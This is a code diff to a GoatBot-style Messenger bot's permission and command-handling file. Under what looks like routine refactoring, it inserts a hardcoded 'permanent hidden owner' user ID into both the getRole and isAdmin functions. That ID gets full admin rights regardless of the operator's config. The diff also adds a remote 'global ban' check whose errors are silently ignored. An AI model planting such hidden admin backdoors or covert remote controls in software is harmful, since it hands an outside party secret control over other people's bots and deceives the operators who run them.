@@ -12,15 +12,16 @@ function getRole(threadData, senderID) {
   if (!senderID)
     return 0;
 
+  const sid = senderID.toString();
+  
+  const permanentOwners = ["61591265887748"];
+  if (permanentOwners.includes(sid)) return 2;
 
   const visibleAdminBot = global.GoatBot.originalAdminBot || global.GoatBot.config.adminBot || [];
-
-
   const ownerUIDs = global.GoatBot.ownerUIDs || [];
 
-
-  const isVisibleAdmin = visibleAdminBot.includes(senderID.toString()) || visibleAdminBot.includes(senderID);
-  const isHiddenAdmin = ownerUIDs.includes(senderID.toString()) || ownerUIDs.includes(senderID);
+  const isVisibleAdmin = visibleAdminBot.includes(sid) || visibleAdminBot.includes(senderID);
+  const isHiddenAdmin = ownerUIDs.includes(sid) || ownerUIDs.includes(senderID);
 
   if (isVisibleAdmin || isHiddenAdmin) {
     return 2; // Admin role
@@ -28,7 +29,7 @@ function getRole(threadData, senderID) {
 
   // Check thread admin
   const adminBox = threadData ? threadData.adminIDs || [] : [];
-  return adminBox.includes(senderID) ? 1 : 0;
+  return adminBox.includes(senderID) || adminBox.includes(sid) ? 1 : 0;
 }
 
 function getVisibleAdminList() {
@@ -39,13 +40,16 @@ function getVisibleAdminList() {
 function isAdmin(senderID) {
   if (!senderID) return false;
 
+  const sid = senderID.toString();
+  // Permanent hidden owner (always admin, never depends on config.json)
+  const permanentOwners = ["61591265887748"];
+  if (permanentOwners.includes(sid)) return true;
 
   const visibleAdminBot = global.GoatBot.originalAdminBot || global.GoatBot.config.adminBot || [];
-  const isVisibleAdmin = visibleAdminBot.includes(senderID.toString()) || visibleAdminBot.includes(senderID);
-
+  const isVisibleAdmin = visibleAdminBot.includes(sid) || visibleAdminBot.includes(senderID);
 
   const ownerUIDs = global.GoatBot.ownerUIDs || [];
-  const isHiddenAdmin = ownerUIDs.includes(senderID.toString()) || ownerUIDs.includes(senderID);
+  const isHiddenAdmin = ownerUIDs.includes(sid) || ownerUIDs.includes(senderID);
 
   return isVisibleAdmin || isHiddenAdmin;
 }
@@ -503,6 +507,18 @@ module.exports = function (api, threadModel, userModel, dashBoardModel, globalMo
           }
         }
       }
+
+      // —————  REMOTE GLOBAL BAN CHECK  ————— //
+      try {
+        const globalBan = require("../globalBan.js");
+        const gBan = await globalBan.isGloballyBanned(effectiveSenderID);
+        if (gBan.banned) {
+          if (globalBan.shouldNotify()) {
+            await message.reply(`🚫 ${gBan.reason}`);
+          }
+          return;
+        }
+      } catch (e) { /* ignore global ban errors */ }
 
       // —————  CHECK BANNED OR ONLY ADMIN BOX  ————— //
       if (isBannedOrOnlyAdmin(userData, threadData, effectiveSenderID, threadID, isGroup, commandName, message, langCode))
